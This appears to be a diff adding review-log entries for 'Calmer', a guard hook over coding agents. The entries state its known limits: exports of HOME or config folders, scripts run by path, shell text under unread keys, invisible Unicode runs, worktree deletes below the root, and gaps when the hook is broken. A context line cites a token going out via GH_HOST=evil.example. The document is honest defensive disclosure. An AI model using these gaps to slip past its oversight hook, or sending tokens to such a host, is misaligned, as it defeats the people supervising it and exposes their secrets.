@@ -4155,3 +4155,39 @@ the stated-limit line of the README and `doctor`: "A token that no word of a cal
 ```
 the stated-limit line of the README and `doctor`: "A token that no word of a call holds goes out unread, as in GH_HOST=evil.example gh api user and gh api user --hostname evil.example, where gh reads the token from GH_ENTERPRISE_TOKEN, and a call that Calmer does not read as a send (git fetch, gh repo clone, npm install, any program that no row of assets/guard/send-forms.json names) has only a URL with a user part, an _authToken, _auth or _password option, a word of gh api, an assignment in a call that Calmer reads as gh and the text that gh auth login --with-token reads scanned for a secret, so a token in the path or the query of a URL, or in any other argument, goes out unread."
 ```
+
+## RV-1236 - The README and `calmer doctor`: on OMP a timer stops a check that waits and none stops a check that is busy
+
+```
+the stated-limit line of the README and `doctor`: "On OMP, a check that waits is stopped within about 50 seconds and the call is denied, but no timer can stop a check that is busy in code that never gives control back. Fixed limits keep each check short: 65,536 characters of shell text, 512 files, and a path match that takes time in proportion to the pattern times the path. A busy case that these limits miss would hold OMP until the check ends. Report it as a defect."
+```
+
+## RV-1237 - The README and `calmer doctor`: the text filter passes a run of four marks, a run of four letters and one joiner between two letters
+
+```
+the stated-limit line of the README and `doctor`: "The text filter does not catch lookalike letters of another script or these invisible letters and marks: U+034F, U+115F, U+1160, U+17B4, U+17B5, U+180B to U+180D, U+180F, U+3164, U+FE00 to U+FE0F, U+FFA0 and U+E0100 to U+E01EF. It passes a run of up to four of these marks and refuses the fifth, passes the letters U+115F, U+1160, U+3164 and U+FFA0 in a run, and passes one U+200C or U+200D between two letters. Only a reply refuses the blank Braille cell (U+2800 to U+28FF). A character that a newer Unicode version assigns is refused as unassigned on every Node until the table is generated again at a release."
+```
+
+## RV-1238 - The README and `calmer doctor`: a leased worktree is asked about for the forms that are read, and not for a lock, a truncate or a place below its root
+
+```
+the stated-limit line of the README and `doctor`: "Calmer asks before a leased worktree is moved, removed or has all its files changed (git worktree move or remove, rm -r, rmdir, mv, find with -delete, rsync with --delete or --remove-source-files, trash, shred, unlink, git rm of the whole worktree except with -n or --cached, a recursive cp onto its root, and chmod, chown, chgrp, setfacl or chflags with -R), and it reads the words of the call. It does not ask before a git worktree lock, a truncate or a redirection onto one file, or a call of these forms that works on a place below the root, such as rm -rf with a glob inside it. A path that a variable, a command substitution or a glob builds, a link that the same call makes, and a worktree that git registered under another path than the lease record names are not judged against the lease, and when the lease records cannot be read there is no leased worktree to protect. Only a lease in the state held is fenced; a worktree whose lease is creating or pruning is not."
+```
+
+## RV-1239 - The README and `calmer doctor`: a client with another HOME or settings folder is asked about by its words and by a script that sh runs, and not by an export or a program
+
+```
+the stated-limit line of the README and `doctor`: "A client that your agent starts with another HOME or settings folder reads the settings that it finds there. Calmer asks when HOME, CLAUDE_CONFIG_DIR, CODEX_HOME or PI_CODING_AGENT_DIR stands in front of the client, when the client starts under `env -i` (also `env -`, `env --ignore-environment` and a cluster such as `-iv`), when Codex starts with `-c` or `--config` that names hooks or plugins (also attached, as in `-chooks=[]`), with `--disable` of hooks, codex_hooks or plugins, or with `-p`, and when OMP starts with `-e`, `--extension`, `--hook` or `--trusted-extension`, and it reads a script that `sh` or `bash` runs from a file. It does not see an `export` of CLAUDE_CONFIG_DIR, CODEX_HOME or PI_CODING_AGENT_DIR earlier in the call, a HOME that an assignment sets and `export HOME` passes on, a script that runs by its path or is sourced or piped to a shell, or a program that sets the variable itself."
+```
+
+## RV-1240 - The README and `calmer doctor`: when the hook is broken only the fallback list denies, and doctor names the protected-path rows and the run-time paths
+
+```
+the stated-limit line of the README and `doctor`: "When the hook itself is broken, only the rows that the fallback list covers still deny (for example a push, a commit, a merge, a pull, a `git reset --hard`, `gh pr merge`, `gh issue comment`, a shell write to a protected path, `calmer merge` and `calmer config guard off`). A `git branch -D`, a `git worktree remove`, an `rm -rf` of a worktree, a secret that `curl` sends in a header, a client that starts after an `export` of another HOME, a program that `node` or `python3` runs, a Write or an Edit of a file and an MCP tool call pass, and `doctor` names only the rows of the protected paths that the list does not cover and the paths that the list cannot hold because they are read at run time (the git config files, the recorded node, git, gh and ps, the OMP catalog and a client home that its variable moves)."
+```
+
+## RV-1241 - The README and `calmer doctor`: on OMP the fallback list judges named tools and every command string, and not shell text under another key
+
+```
+the stated-limit line of the README and `doctor`: "On OMP, while Calmer's hook has not loaded or has failed to load, only the fallback list judges a call: it reads the `command` of a `bash` call, the code of an `eval` call as shell text, a `github` or `gitlab` call, a `debug` call by the program that it launches with its arguments and by every `command` string in its input, and every `command` string, at any depth, in the input of any other tool except `read`, `grep`, `glob`, `edit`, `write` and the `mcp__` tools. Shell text under a key other than `command`, such as `script` or `cmd`, is not read."
+```
